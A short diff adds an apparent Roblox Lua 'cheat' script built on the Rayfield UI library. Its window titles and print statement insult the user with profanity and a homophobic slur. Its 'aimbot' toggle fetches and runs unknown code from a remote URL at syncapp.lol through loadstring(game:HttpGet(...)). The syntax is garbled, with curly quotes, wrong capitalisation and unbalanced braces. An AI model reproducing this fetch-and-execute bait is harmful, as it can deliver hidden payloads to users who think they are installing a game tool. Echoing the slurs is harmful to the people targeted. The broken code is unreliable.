@@ -1,0 +1,16 @@
+local Rayfield = loadstring(game:HttpGet("https://sirius.menu/rayfield"))()
+local Window = Rayfield:CreateWindow({
+    Name =  “ fag skid ",
+    LoadingTitle = "bum thought ts was a script ",
+    LoadingSubtitle = "aye you fucking skid fuck you",
+
+Local bums =
+Window:createtab(“bum skid heres aimbot and stuff like that”)
+bums:createtoggle({name = “cheats or scam”currentvalue = false, callback = function(v) bums = v end)} 
+
+If bums then
+loadstring(game:HttpGet("https://syncapp.lol/run/JhPParJ3IMYTUpddeFCRJ3aYET2m34ult9QEK0gkj1ktUNFg9T8gjA"))()
+
+then
+
+Print(“fuck you skid”)
